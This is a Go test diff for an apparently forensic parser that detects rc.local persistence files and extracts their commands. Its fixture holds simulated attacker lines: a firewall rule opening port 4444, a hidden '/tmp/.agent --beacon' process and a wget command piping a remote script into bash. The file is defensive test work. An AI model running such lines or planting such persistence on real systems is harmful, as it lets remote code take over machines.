@@ -39,6 +39,9 @@ func TestDetectAndNonCollision(t *testing.T) {
 		"home/alice/.config/systemd/user/agent.service",
 		"root/.ssh/authorized_keys",
 		"home/alice/.ssh/authorized_keys2",
+		"etc/rc.local",
+		"etc/rc.d/rc.local",
+		"image/etc/rc.local",
 	} {
 		if !p.Detect(okPath) {
 			t.Errorf("Detect(%q) = false, want true", okPath)
@@ -52,6 +55,9 @@ func TestDetectAndNonCollision(t *testing.T) {
 		"var/log/syslog",
 		"tmp/authorized_keys",
 		"var/spool/cron/atjobs/a00001",
+		"tmp/rc.local",
+		"home/alice/rc.local",
+		"etc/rc.local.bak",
 	} {
 		if p.Detect(badPath) {
 			t.Errorf("Detect(%q) = true, want false", badPath)
@@ -233,5 +239,49 @@ func TestParseSSHAuthorizedKeysAndFingerprint(t *testing.T) {
 	}
 	if res.Coverage == nil || res.Coverage.Mapped != 2 || res.Coverage.Unmapped != 1 || res.Coverage.RecordsRead != 3 {
 		t.Errorf("Coverage = %+v, want read=3 mapped=2 unmapped=1", res.Coverage)
+	}
+}
+
+func TestParseRCLocal(t *testing.T) {
+	body := strings.Join([]string{
+		"#!/bin/sh -e",
+		"#",
+		"# rc.local - executed at the end of each multiuser runlevel.",
+		"",
+		"iptables -I INPUT -p tcp --dport 4444 -j ACCEPT",
+		"/tmp/.agent --beacon &",
+		"wget -qO- http://198.51.100.20/boot.sh | bash",
+		"exit 0",
+	}, "\n") + "\n"
+
+	for _, rel := range []string{"etc/rc.local", "etc/rc.d/rc.local"} {
+		full := writeRel(t, rel, body)
+		res, err := New().ParseWithContext(full, parsers.ParseContext{EvidencePath: rel})
+		if err != nil {
+			t.Fatalf("ParseWithContext(%s): %v", rel, err)
+		}
+		if len(res.Events) != 3 {
+			t.Fatalf("%s: got %d events, want 3 (shebang, comments, blank lines, exit 0 skipped)", rel, len(res.Events))
+		}
+		e0 := res.Events[0]
+		if e0.EventType != model.EventLinuxSystemdUnit || e0.ArtifactType != model.ArtifactLinuxPersistence {
+			t.Errorf("e0 type=%q artifact=%q", e0.EventType, e0.ArtifactType)
+		}
+		if !e0.Timestamp.IsZero() {
+			t.Error("rc.local event must have zero Timestamp")
+		}
+		if e0.Extra["init_flavor"] != "rc_local" || e0.Extra["source_path"] != rel {
+			t.Errorf("e0 Extra = %+v", e0.Extra)
+		}
+		if e0.CommandLine != "iptables -I INPUT -p tcp --dport 4444 -j ACCEPT" || e0.ProcessName != "iptables" {
+			t.Errorf("e0 cmd=%q proc=%q", e0.CommandLine, e0.ProcessName)
+		}
+		e1 := res.Events[1]
+		if e1.CommandLine != "/tmp/.agent --beacon &" || e1.ProcessPath != "/tmp/.agent" || e1.ProcessName != ".agent" {
+			t.Errorf("e1 cmd=%q path=%q name=%q", e1.CommandLine, e1.ProcessPath, e1.ProcessName)
+		}
+		if e0.ComputeDedupHash() == e1.ComputeDedupHash() {
+			t.Error("distinct rc.local commands must have distinct DedupHashes")
+		}
 	}
 }
